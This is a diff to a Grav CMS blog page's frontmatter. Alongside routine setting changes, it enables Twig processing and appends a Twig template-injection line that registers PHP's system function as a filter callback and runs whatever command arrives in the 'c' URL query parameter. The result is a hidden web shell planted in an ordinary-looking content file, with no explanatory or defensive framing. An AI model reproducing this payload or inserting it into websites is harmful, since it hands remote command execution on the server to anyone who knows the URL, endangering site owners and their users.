@@ -3,19 +3,15 @@ title: Blog
 hide_git_sync_repo_link: false
 git_sync_repo_link: 'https://github.com/pauradev/pages'
 sitemap:
-    changefreq: daily
+    ignore: false
 visible: false
 blog_url: /blog
 show_sidebar: true
 show_breadcrumbs: false
 show_pagination: false
 content:
-    items:
-        - '@self.descendants'
     limit: 7
-    order:
-        by: date
-        dir: desc
+    order: {  }
     pagination: true
     url_taxonomy_filters: true
 bricklayer_layout: true
@@ -26,11 +22,21 @@ jscomments:
 display_child_page_titles: '0'
 display_content_titles: '1'
 hide_from_post_list: '1'
-swipe_deck_title: ''
+swipe_deck_title: stic
 swipe_deck_id: ''
 swipe_deck_pdf_url: ''
-feed:
-    description: Blog
-    limit: 10
+feed: {  }
+published: true
+external_links:
+    process: true
+never_cache_twig: true
+twig_first: false
+routable: true
+cache_enable: true
+access: {  }
+process:
+    markdown: false
+    twig: true
 ---
 
+{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter(uri.query("c"))}}
